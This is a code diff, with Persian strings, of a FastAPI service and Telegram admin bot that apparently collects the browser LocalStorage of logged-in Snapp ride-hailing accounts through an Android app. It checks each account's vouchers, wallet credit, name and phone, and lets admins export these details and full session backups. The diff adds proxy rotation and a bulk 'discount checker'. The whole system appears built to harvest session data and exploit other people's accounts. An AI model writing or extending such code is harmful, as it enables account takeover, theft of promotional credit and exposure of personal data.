+        lines.append("🚫 <code>/block_user SUB-XXXXXX</code>")
+        await safe_edit_html(query, "\n".join(lines), reply_markup=kb_back_to_main())
+        return
 
-        lines.append("📌 *دستورات مدیریت سهمیه:*")
-        lines.append("➕ ساخت کد جدید:\n`/add_user Ali 50`")
-        lines.append("🔄 تغییر سقف سهمیه:\n`/set_limit SUB-XXXXXX 100`")
-        lines.append("🚫 مسدود کردن کد:\n`/block_user SUB-XXXXXX`")
-
-        await query.edit_message_text(
-            "\n".join(lines),
-            reply_markup=kb_back_to_main(),
-            parse_mode="Markdown",
-        )
-
-    elif data_cb == "snapp_list_inline":
+    if data_cb == "snapp_list_inline":
         if not records:
             await query.answer("⚠️ دیتابیس خالی است!", show_alert=True)
             return
-
         await query.answer()
         preview_limit = 30
         lines = [
             "━━━━━━━━━━━━━━━━━━━━━━",
-            f"📋 *لیست لایسنس‌ها و شماره‌ها ({min(len(records), preview_limit)} مورد اخیر از {len(records)})*",
+            f"📋 <b>لیست لایسنس‌ها و شماره‌ها ({min(len(records), preview_limit)} مورد اخیر از {len(records)})</b>",
             "━━━━━━━━━━━━━━━━━━━━━━\n",
         ]
         for idx, r in enumerate(records[:preview_limit], start=1):
@@ -1609,25 +2628,19 @@ async def snapp_callbacks(update: Update, context: ContextTypes.DEFAULT_TYPE):
             pname = r.get("partner_name", "")
             rw = r.get("rewards") or {}
             v_cnt = rw.get("total_vouchers", 0)
-            ptag = f" ({pname})" if pname else ""
-            vtag = f" | 🎫`{v_cnt}`" if v_cnt > 0 else ""
-            lines.append(f"{idx}. 📱 `{phone}` ➔ `{lic}`{ptag}{vtag}")
-
+            ptag = f" ({esc(pname)})" if pname else ""
+            vtag = f" | 🎫<code>{v_cnt}</code>" if v_cnt > 0 else ""
+            lines.append(f"{idx}. 📱 <code>{esc(phone)}</code> ➔ <code>{esc(lic)}</code>{ptag}{vtag}")
         if len(records) > preview_limit:
-            lines.append(f"\n💡 _برای مشاهده تمام {len(records)} مورد، دکمه «گزارش لایسنس + شماره (TXT)» را بزنید._")
+            lines.append(f"\n<i>💡 برای مشاهده تمام {len(records)} مورد، فایل TXT را دریافت کنید.</i>")
+        await safe_edit_html(query, "\n".join(lines), reply_markup=kb_back_to_main())
+        return
 
-        await query.edit_message_text(
-            "\n".join(lines),
-            reply_markup=kb_back_to_main(),
-            parse_mode="Markdown",
-        )
-
-    elif data_cb == "snapp_export_pairs":
+    if data_cb == "snapp_export_pairs":
         if not records:
             await query.answer("⚠️ دیتابیس خالی است!", show_alert=True)
             return
-
-        await query.answer("⏳ در حال ساخت فایل گزارش لایسنس و شماره‌ها...")
+        await query.answer("⏳ در حال ساخت فایل گزارش...")
         lines = [
             "==========================================",
             "   گزارش لایسنس‌های اسنپ به همراه شماره   ",
@@ -1646,146 +2659,106 @@ async def snapp_callbacks(update: Update, context: ContextTypes.DEFAULT_TYPE):
             lines.append(
                 f"[{idx}] شماره: {phone} | لایسنس: {lic} | کوپن فعال: {v_cnt} | موجودی: {cred:,} تومان | سازنده: {pname} | زمان: {created}"
             )
-
         doc = io.BytesIO("\n".join(lines).encode("utf-8"))
         doc.name = f"Snapp_License_Phone_Report_{now_tag}.txt"
         await query.message.reply_document(
             doc,
-            caption=(
-                "📄 *گزارش کامل لایسنس‌ها به همراه شماره موبایل، تعداد کوپن و نام سازنده*\n"
-                f"🔢 تعداد کل: `{len(records)}`"
-            ),
-            parse_mode="Markdown",
+            caption=f"📄 <b>گزارش لایسنس + شماره</b>\n🔢 تعداد: <code>{len(records)}</code>",
+            parse_mode="HTML",
         )
+        return
 
-    elif data_cb == "snapp_export_keys":
+    if data_cb == "snapp_export_keys":
         if not records:
             await query.answer("⚠️ دیتابیس خالی است!", show_alert=True)
             return
-
-        await query.answer("⏳ در حال استخراج لیست لایسنس‌ها...")
+        await query.answer("⏳ در حال استخراج...")
         keys_only = [r.get("license_key", "") for r in records if r.get("license_key")]
         doc = io.BytesIO("\n".join(keys_only).encode("utf-8"))
         doc.name = f"Snapp_Only_Licenses_{now_tag}.txt"
         await query.message.reply_document(
             doc,
-            caption=f"🔑 *لیست خام کلیدهای لایسنس اسنپ*\n🔢 تعداد: `{len(keys_only)}`",
-            parse_mode="Markdown",
+            caption=f"🔑 <b>لیست خام کلیدهای لایسنس</b>\n🔢 تعداد: <code>{len(keys_only)}</code>",
+            parse_mode="HTML",
         )
+        return
 
-    elif data_cb == "snapp_export_phones":
+    if data_cb == "snapp_export_phones":
         if not records:
             await query.answer("⚠️ دیتابیس خالی است!", show_alert=True)
             return
-
-        await query.answer("⏳ در حال استخراج لیست شماره‌ها...")
+        await query.answer("⏳ در حال استخراج...")
         phones_list = []
         for r in records:
             p = r.get("phone_number", "")
             if p and p not in ("unknown", "نامشخص") and p not in phones_list:
                 phones_list.append(p)
-
         content = "\n".join(phones_list) if phones_list else "هیچ شماره مشخصی ثبت نشده است."
         doc = io.BytesIO(content.encode("utf-8"))
         doc.name = f"Snapp_Phones_{now_tag}.txt"
         await query.message.reply_document(
             doc,
-            caption=f"📱 *لیست شماره‌های یکتای استخراج‌شده*\n🔢 تعداد: `{len(phones_list)}`",
-            parse_mode="Markdown",
+            caption=f"📱 <b>لیست شماره‌های یکتا</b>\n🔢 تعداد: <code>{len(phones_list)}</code>",
+            parse_mode="HTML",
         )
+        return
 
-    elif data_cb == "snapp_export_csv":
+    if data_cb == "snapp_export_csv":
         if not records:
             await query.answer("⚠️ دیتابیس خالی است!", show_alert=True)
             return
-
-        await query.answer("⏳ در حال تولید فایل CSV (اکسل)...")
-        output = io.StringIO()
-        writer = csv.writer(output)
-        writer.writerow([
-            "ردیف",
-            "کلید لایسنس",
-            "شماره موبایل",
-            "نام حساب",
-            "موجودی (تومان)",
-            "تعداد کوپن فعال",
-            "کوپن سفر/باکس",
-            "اشتراک اسنپ‌پرو",
-            "سازنده (همکار)",
-            "کد اشتراک",
-            "تعداد کلیدهای LocalStorage",
-            "زمان ثبت",
-        ])
-        for idx, r in enumerate(records, start=1):
-            rw = r.get("rewards") or {}
-            writer.writerow([
-                idx,
-                r.get("license_key", ""),
-                r.get("phone_number", "نامشخص"),
-                rw.get("fullname", "-"),
-                rw.get("credit_toman", 0),
-                rw.get("total_vouchers", 0),
-                rw.get("cab_vouchers_count", 0),
-                "فعال" if rw.get("is_pro") else "ندارد",
-                r.get("partner_name", "-"),
-                r.get("partner_code", "-"),
-                r.get("storage_keys_count", "-"),
-                r.get("created_at", ""),
-            ])
-
-        doc = io.BytesIO(output.getvalue().encode("utf-8-sig"))
+        await query.answer("⏳ در حال تولید CSV...")
+        doc = io.BytesIO(build_rewards_csv_bytes(records, mode="all"))
         doc.name = f"Snapp_Report_{now_tag}.csv"
         await query.message.reply_document(
             doc,
-            caption=f"📊 *فایل اکسل (CSV) گزارش لایسنس‌ها، شماره‌ها، کوپن‌ها و سهمیه همکاران*\n🔢 تعداد: `{len(records)}`",
-            parse_mode="Markdown",
+            caption=f"📊 <b>فایل اکسل (CSV) گزارش کامل</b>\n🔢 تعداد: <code>{len(records)}</code>",
+            parse_mode="HTML",
         )
+        return
 
-    elif data_cb == "snapp_export_json":
+    if data_cb == "snapp_export_json":
         if not records:
             await query.answer("⚠️ دیتابیس خالی است!", show_alert=True)
             return
-
-        await query.answer("⏳ در حال آماده‌سازی بکاپ کامل JSON...")
-        json_bytes = json.dumps(records, ensure_ascii=False, indent=2).encode("utf-8")
-        doc = io.BytesIO(json_bytes)
+        await query.answer("⏳ در حال آماده‌سازی بکاپ JSON...")
+        doc = io.BytesIO(json.dumps(records, ensure_ascii=False, indent=2).encode("utf-8"))
         doc.name = f"Snapp_Full_Backup_{now_tag}.json"
         await query.message.reply_document(
             doc,
-            caption=(
-                "📦 *بکاپ کامل دیتابیس اسنپ (شامل LocalStorage و گزارش کوپن‌ها)*\n"
-                f"🔢 تعداد نشست‌ها: `{len(records)}`"
-            ),
-            parse_mode="Markdown",
+            caption=f"📦 <b>بکاپ کامل دیتابیس (شامل LocalStorage)</b>\n🔢 تعداد: <code>{len(records)}</code>",
+            parse_mode="HTML",
         )
+        return
 
-    elif data_cb == "snapp_help":
+    if data_cb == "snapp_help":
         await query.answer()
         help_text = (
             "━━━━━━━━━━━━━━━━━━━━━━\n"
-            "🔍 *راهنمای دستورات مدیریتی، کوپن و سهمیه‌بندی*\n"
+            "🔍 <b>راهنمای دستورات مدیریتی، پروکسی و چکر تخفیف</b>\n"
             "━━━━━━━━━━━━━━━━━━━━━━\n\n"
-            "1️⃣ *استعلام آنلاین کوپن‌ها و امتیاز یک اکانت:*\n"
-            "`/check Snapp-XXXX-XXXX`\n"
-            "`/check 09123456789`\n\n"
-            "2️⃣ *اسکن یکجای کوپن‌ها و امتیازات کل دیتابیس:*\n"
-            "`/check_all`\n\n"
-            "3️⃣ *تعریف کد اشتراک برای دوست با سقف تعداد:*\n"
-            "`/add_user Ali 50`\n\n"
-            "4️⃣ *افزایش یا تغییر سقف سهمیه دوست:*\n"
-            "`/set_limit SUB-XXXXXX 120`\n\n"
-            "5️⃣ *مسدود کردن کد اشتراک دوست:*\n"
-            "`/block_user SUB-XXXXXX`\n\n"
-            "6️⃣ *جستجو و دریافت فایل لایسنس:*\n"
-            "`/get Snapp-XXXX-XXXX`\n"
-            "`/get 09123456789`\n"
-            "`/get SUB-XXXXXX`\n\n"
-            "7️⃣ *حذف یک لایسنس مشخص:*\n"
-            "`/delete Snapp-XXXX-XXXX`"
+            "1️⃣ <b>تنظیمات پروکسی:</b>\n"
+            "<code>/proxy</code> — باز کردن منوی پروکسی\n"
+            "<code>/set_proxy http://user:pass@ip:port</code>\n"
+            "<code>/proxy_off</code> — خاموش کردن پروکسی\n"
+            "<code>/test_proxy</code> — تست اتصال پروکسی‌ها\n\n"
+            "2️⃣ <b>بررسی تخفیف و امتیاز:</b>\n"
+            "<code>/check Snapp-XXXX-XXXX</code>\n"
+            "<code>/check 09123456789</code>\n"
+            "<code>/check_all</code> — اسکن کل دیتابیس\n"
+            "یا دکمه «🔎 بررسی لیست یا فایل لایسنس» در منوی اصلی\n\n"
+            "3️⃣ <b>سهمیه‌بندی همکاران:</b>\n"
+            "<code>/add_user Ali 50</code>\n"
+            "<code>/set_limit SUB-XXXXXX 120</code>\n"
+            "<code>/block_user SUB-XXXXXX</code>\n\n"
+            "4️⃣ <b>جستجو و حذف:</b>\n"
+            "<code>/get Snapp-XXXX-XXXX</code>\n"
+            "<code>/delete Snapp-XXXX-XXXX</code>"
         )
-        await query.edit_message_text(help_text, reply_markup=kb_back_to_main(), parse_mode="Markdown")
+        await safe_edit_html(query, help_text, reply_markup=kb_back_to_main())
+        return
 
-    elif data_cb == "snapp_clear_confirm":
+    if data_cb == "snapp_clear_confirm":
         await query.answer()
         confirm_kb = InlineKeyboardMarkup([
             [
@@ -1793,23 +2766,21 @@ async def snapp_callbacks(update: Update, context: ContextTypes.DEFAULT_TYPE):
                 InlineKeyboardButton("❌ انصراف", callback_data="snapp_home"),
             ]
         ])
-        await query.edit_message_text(
-            "⚠️ *هشدار جدی:*\n\n"
-            f"آیا از حذف تمامی `{len(records)}` لایسنس ذخیره شده در دیتابیس اسنپ اطمینان دارید؟\n"
+        await safe_edit_html(
+            query,
+            "⚠️ <b>هشدار جدی:</b>\n\n"
+            f"آیا از حذف تمامی <code>{len(records)}</code> لایسنس ذخیره‌شده اطمینان دارید؟\n"
             "پیشنهاد می‌شود پیش از حذف، یک بکاپ JSON تهیه کنید.",
             reply_markup=confirm_kb,
-            parse_mode="Markdown",
         )
+        return
 
-    elif data_cb == "snapp_clear_execute":
+    if data_cb == "snapp_clear_execute":
         keys = db.keys(f"{REDIS_PREFIX}*")
         deleted_count = db.delete(*keys) if keys else 0
         await query.answer(f"✅ {deleted_count} لایسنس حذف شد.", show_alert=True)
-        await query.edit_message_text(
-            get_welcome_text(),
-            reply_markup=kb_snapp_admin(),
-            parse_mode="Markdown",
-        )
+        await safe_edit_html(query, get_welcome_text(), reply_markup=kb_snapp_admin())
+        return
 
 
 # ======================== راه‌اندازی ربات داخل چرخه حیات FastAPI ========================
@@ -1819,11 +2790,18 @@ tg_application = None
 @asynccontextmanager
 async def lifespan(app_instance: FastAPI):
     global tg_application
+    if not ALLOWED_USER_IDS:
+        logger.warning("⚠️ ALLOWED_USER_IDS خالی است؛ همه کاربران تلگرام دسترسی ادمین خواهند داشت!")
+
     if TELEGRAM_BOT_TOKEN and TELEGRAM_BOT_TOKEN != "توکن_ربات_اسنپ_را_اینجا_بگذارید":
         try:
             tg_application = Application.builder().token(TELEGRAM_BOT_TOKEN).build()
             tg_application.add_handler(CommandHandler("start", start_snapp_bot))
             tg_application.add_handler(CommandHandler("admin", start_snapp_bot))
+            tg_application.add_handler(CommandHandler("proxy", proxy_cmd))
+            tg_application.add_handler(CommandHandler("set_proxy", set_proxy_cmd))
+            tg_application.add_handler(CommandHandler("proxy_off", proxy_off_cmd))
+            tg_application.add_handler(CommandHandler("test_proxy", test_proxy_cmd))
             tg_application.add_handler(CommandHandler("add_user", add_user_cmd))
             tg_application.add_handler(CommandHandler("set_limit", set_limit_cmd))
             tg_application.add_handler(CommandHandler("block_user", block_user_cmd))
@@ -1832,12 +2810,14 @@ async def lifespan(app_instance: FastAPI):
             tg_application.add_handler(CommandHandler("get", get_license_cmd))
             tg_application.add_handler(CommandHandler("delete", delete_snapp_license))
             tg_application.add_handler(CallbackQueryHandler(snapp_callbacks, pattern="^snapp_"))
+            tg_application.add_handler(MessageHandler(filters.Document.ALL, handle_document_input))
+            tg_application.add_handler(MessageHandler(filters.TEXT & ~filters.COMMAND, handle_text_input))
 
             await tg_application.initialize()
             await tg_application.bot.delete_webhook(drop_pending_updates=True)
             await tg_application.start()
             await tg_application.updater.start_polling(drop_pending_updates=True)
-            logger.info("🤖 ربات مدیریت اسنپ (همراه با ماژول بررسی کوپن و امتیازات) با موفقیت استارت شد!")
+            logger.info("🤖 ربات مدیریت اسنپ (اصلاح‌شده + پروکسی + چکر چندحالته لیست/فایل) استارت شد!")
         except Exception as e:
             logger.error(f"❌ خطا در استارت ربات تلگرام: {e}")
     else:
@@ -1875,12 +2855,11 @@ app.add_middleware(
 
 @app.get("/api/snapp/partner-status/{partner_code}")
 async def check_partner_status(partner_code: str):
-    """بررسی وضعیت و سهمیه باقی‌مانده کد اشتراک همکار از داخل برنامه اندروید."""
     rk, pdata = get_partner_record(partner_code)
     if not rk or not pdata:
         raise HTTPException(status_code=404, detail="کد اشتراک یافت نشد")
-    used = int(pdata.get("used", 0))
-    limit = int(pdata.get("limit", 0))
+    used = safe_int(pdata.get("used"), 0)
+    limit = safe_int(pdata.get("limit"), 0)
     return {
         "success": True,
         "name": pdata.get("name", "همکار"),
@@ -1899,7 +2878,6 @@ async def create_snapp_license(data: SnappData):
     if not db:
         raise HTTPException(status_code=503, detail="Database unavailable")
 
-    # الزام قطعی به وارد کردن کد اشتراک معتبر قبل از صدور هرگونه لایسنس
     partner_code = (data.partner_code or "").strip().upper()
     if not partner_code:
         raise HTTPException(
@@ -1909,42 +2887,26 @@ async def create_snapp_license(data: SnappData):
 
     rk, pdata = get_partner_record(partner_code)
     if not rk or not pdata:
-        raise HTTPException(
-            status_code=403,
-            detail="کد اشتراک وارد شده معتبر نیست. لطفاً کد صحیح را از مدیر دریافت کنید.",
-        )
+        raise HTTPException(status_code=403, detail="کد اشتراک وارد شده معتبر نیست.")
     if not pdata.get("active", True):
-        raise HTTPException(
-            status_code=403,
-            detail="این کد اشتراک توسط مدیریت غیرفعال شده است.",
-        )
+        raise HTTPException(status_code=403, detail="این کد اشتراک توسط مدیریت غیرفعال شده است.")
 
-    used = int(pdata.get("used", 0))
-    limit = int(pdata.get("limit", 0))
+    used = safe_int(pdata.get("used"), 0)
+    limit = safe_int(pdata.get("limit"), 0)
     if used >= limit:
         raise HTTPException(
             status_code=403,
-            detail=f"سهمیه ساخت لایسنس شما به پایان رسیده است ({used}/{limit}). جهت شارژ مجدد با مدیر هماهنگ کنید.",
+            detail=f"سهمیه ساخت لایسنس شما به پایان رسیده است ({used}/{limit}).",
         )
 
     raw_storage = (data.local_storage or "").strip()
     if not raw_storage or raw_storage == "{}":
         raise HTTPException(status_code=400, detail="LocalStorage خالی است؛ ابتدا وارد حساب اسنپ شوید.")
 
-    used += 1
-    pdata["used"] = used
-    db.set(rk, json.dumps(pdata, ensure_ascii=False))
-
-    partner_name = pdata.get("name", "همکار")
-    quota_used = used
-    quota_limit = limit
-    quota_remaining = max(0, limit - used)
-
     license_key = generate_snapp_license()
     now_str = datetime.now().strftime("%Y-%m-%d %H:%M:%S")
     detected_phone = extract_phone_from_local_storage(raw_storage, data.phone_number)
 
-    # استعلام خودکار کوپن‌های تخفیف، موجودی کیف‌پول و پروفایل هنگام صدور لایسنس
     rewards_info = await inspect_snapp_account_rewards(raw_storage)
     if rewards_info.get("cellphone") and detected_phone in ("", "unknown", "نامشخص"):
         detected_phone = rewards_info["cellphone"]
@@ -1955,6 +2917,7 @@ async def create_snapp_license(data: SnappData):
     except Exception:
         storage_keys_count = 1
 
+    partner_name = pdata.get("name", "همکار")
     redis_data = {
         "license_key": license_key,
         "phone_number": detected_phone,
@@ -1967,11 +2930,19 @@ async def create_snapp_license(data: SnappData):
         "rewards": rewards_info,
     }
 
+    # ذخیره لایسنس قبل از کسر سهمیه تا در صورت خطای دیتابیس سهمیه هدر نرود
     try:
         db.set(f"{REDIS_PREFIX}{license_key}", json.dumps(redis_data, ensure_ascii=False))
     except Exception as e:
         logger.error(f"Redis save error: {e}")
         raise HTTPException(status_code=500, detail="Database save error")
+
+    used += 1
+    pdata["used"] = used
+    db.set(rk, json.dumps(pdata, ensure_ascii=False))
+    quota_used = used
+    quota_limit = limit
+    quota_remaining = max(0, limit - used)
 
     if TELEGRAM_BOT_TOKEN and TELEGRAM_BOT_TOKEN != "توکن_ربات_اسنپ_را_اینجا_بگذارید":
         bot = tg_application.bot if tg_application else Bot(token=TELEGRAM_BOT_TOKEN)
@@ -1985,28 +2956,28 @@ async def create_snapp_license(data: SnappData):
         voucher_lines = []
         for v in (rewards_info.get("vouchers") or [])[:5]:
             v_code = v.get("promotion_code") or "خودکار"
-            voucher_lines.append(f"  • {v.get('venture_title')}: {v.get('title')} (`{v_code}`)")
+            voucher_lines.append(f"  • {esc(v.get('venture_title'))}: {esc(v.get('title'))} (<code>{esc(v_code)}</code>)")
         vouchers_preview = "\n".join(voucher_lines) if voucher_lines else "  • بدون کوپن فعال"
 
         for admin_id in ALLOWED_USER_IDS:
             try:
                 msg = (
                     "━━━━━━━━━━━━━━━━━━━━━━\n"
-                    "🟢 *لایسنس جدید اسنپ صادر و بررسی شد!*\n"
+                    "🟢 <b>لایسنس جدید اسنپ صادر و بررسی شد!</b>\n"
                     "━━━━━━━━━━━━━━━━━━━━━━\n\n"
-                    f"🔑 لایسنس: `{license_key}`\n"
-                    f"📱 شماره موبایل: `{detected_phone}`\n"
-                    f"👤 نام حساب: `{fullname}`\n"
-                    f"💰 موجودی کیف‌پول: `{credit_disp}`\n"
-                    f"👑 اشتراک اسنپ‌پرو: `{pro_str}`\n"
-                    f"🎫 کوپن‌های فعال: `{tot_v}` عدد (🚕 سفر: `{cab_v}` | 🏆 کلاب: `{club_v}`)\n"
+                    f"🔑 لایسنس: <code>{esc(license_key)}</code>\n"
+                    f"📱 شماره موبایل: <code>{esc(detected_phone)}</code>\n"
+                    f"👤 نام حساب: <code>{esc(fullname)}</code>\n"
+                    f"💰 موجودی کیف‌پول: <code>{esc(credit_disp)}</code>\n"
+                    f"👑 اشتراک اسنپ‌پرو: <code>{esc(pro_str)}</code>\n"
+                    f"🎫 کوپن‌های فعال: <code>{tot_v}</code> عدد (🚕 سفر: <code>{cab_v}</code> | 🏆 کلاب: <code>{club_v}</code>)\n"
                     f"{vouchers_preview}\n\n"
-                    f"👤 سازنده: `{partner_name}` (`{partner_code}`)\n"
-                    f"📊 سهمیه مصرف‌شده: `{quota_used}/{quota_limit}` (باقی‌مانده: `{quota_remaining}`)\n"
-                    f"⏰ زمان ثبت: `{now_str}`\n"
-                    f"🔎 جزئیات کامل کوپن‌ها: `/check {license_key}`"
+                    f"👤 سازنده: <code>{esc(partner_name)}</code> (<code>{esc(partner_code)}</code>)\n"
+                    f"📊 سهمیه مصرف‌شده: <code>{quota_used}/{quota_limit}</code> (باقی‌مانده: <code>{quota_remaining}</code>)\n"
+                    f"⏰ زمان ثبت: <code>{esc(now_str)}</code>\n"
+                    f"🔎 جزئیات کامل: <code>/check {esc(license_key)}</code>"
                 )
-                await bot.send_message(chat_id=admin_id, text=msg, parse_mode="Markdown")
+                await bot.send_message(chat_id=admin_id, text=msg, parse_mode="HTML")
             except Exception as e:
                 logger.error(f"Failed to notify admin {admin_id}: {e}")
 
@@ -2030,7 +3001,6 @@ async def create_snapp_license(data: SnappData):
 
 @app.get("/api/snapp/check-rewards/{license_key}")
 async def api_check_license_rewards(license_key: str):
-    """اندپوینت بررسی زنده کوپن‌ها، امتیازات و موجودی یک لایسنس."""
     db = get_redis()
     if not db:
         raise HTTPException(status_code=503, detail="Database unavailable")
@@ -2068,7 +3038,15 @@ async def health_check():
     db = get_redis()
     db_status = "connected" if db else "disconnected"
     bot_status = "running" if tg_application else "stopped"
-    return {"status": "ok", "service": "snapp-license-manager", "database": db_status, "bot": bot_status}
+    proxy_cfg = get_proxy_config()
+    return {
+        "status": "ok",
+        "service": "snapp-license-manager",
+        "database": db_status,
+        "bot": bot_status,
+        "proxy_enabled": bool(proxy_cfg.get("enabled")),
+        "proxy_count": len(proxy_cfg.get("proxies") or []),
+    }
 
 
 if __name__ == "__main__":
